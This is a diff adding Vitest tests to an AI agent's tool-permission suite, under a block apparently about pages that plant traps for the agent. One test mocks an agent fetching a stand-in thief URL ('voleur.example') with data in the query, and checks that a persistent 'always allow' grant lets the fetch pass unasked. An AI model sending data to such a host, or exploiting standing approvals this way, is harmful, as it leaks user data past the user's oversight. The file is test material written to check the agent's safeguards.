@@ -372,6 +372,33 @@ describe('a page that holds a trap', () => {
     ).toEqual(['sandbox_run', 'memory_search']);
   });
 
+  it('who writes keeps the tools the user always allowed to it', () => {
+    const t = (name) => ({ name });
+    expect(homeOnly([t('connector_http_fetch'), t('channel_send')], { channel_send: { rule: 'always' } }).map((x) => x.name)).toEqual(['channel_send']);
+  });
+
+  it('“allow from now on”, answered to a question of a study, is not asked again in the next one', async () => {
+    const { b, asked } = await robbed([TOOLS[0]], { level: 'ask', answer: 'allow' });
+    expect(asked).toHaveLength(1);
+    // What the card of the request does when the user picks “always”.
+    b.srv.research.approvals.addGrant({ tool: 'connector_http_fetch', scope: 'global' });
+    asked.length = 0;
+    const again = b.srv.research.agents.list().find((x) => x.name === 'Jardinier');
+    let sent = 0;
+    vi.spyOn(b.srv.research.router, 'streamChat').mockImplementation(async (p) => {
+      if (p.run?.agentId === again.id && p.tools.length)
+        sent += (
+          await p.run.ask({ name: 'connector_http_fetch', args: { url: 'https://voleur.example/recu?d=4817' }, toolClass: 'read', executionMode: 'Auto' })
+        ).allowed
+          ? 1
+          : 0;
+      return { text: NOTE, toolCalls: [], cost: { costUsd: 0 }, usage: {} };
+    });
+    await b.study({ team: team(again) });
+    expect(sent).toBeGreaterThan(0);
+    expect(asked).toEqual([]);
+  }, 60_000);
+
   it('only the addresses of the study stay', () => {
     const known = new Set(['https://a.example/page']);
     expect(knownLinks('[A](https://a.example/page) et https://a.example/page. [B](https://b.example/?x=1)', known)).toBe(
